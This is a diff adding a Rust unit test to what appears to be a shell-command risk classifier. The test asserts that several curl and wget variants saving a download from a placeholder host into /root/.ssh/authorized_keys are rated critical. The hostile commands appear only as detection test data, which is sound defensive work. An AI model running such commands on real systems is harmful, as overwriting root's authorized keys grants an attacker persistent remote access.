@@ -146,3 +146,18 @@ fn a_letter_of_more_than_one_byte_among_short_options_stops_nothing() {
         let _ = reasons(cmd);
     }
 }
+
+#[test]
+fn a_download_saved_as_ssh_keys_with_options_together_is_critical() {
+    for cmd in [
+        "curl -so /root/.ssh/authorized_keys http://x/y",
+        "curl -sSLo/root/.ssh/authorized_keys http://x/y",
+        "wget -qO /root/.ssh/authorized_keys http://x/y",
+        "wget -qO/root/.ssh/authorized_keys http://x/y",
+        "curl -o /root/.ssh/authorized_keys http://x/y",
+    ] {
+        assert_eq!(worst(cmd), Some(Severity::Critical), "{cmd}: {:?}", reasons(cmd));
+    }
+    // another letter's value is no file: curl -H takes a header
+    assert!(worst("curl -sH o/root/.ssh/authorized_keys http://x/y") < Some(Severity::Critical));
+}
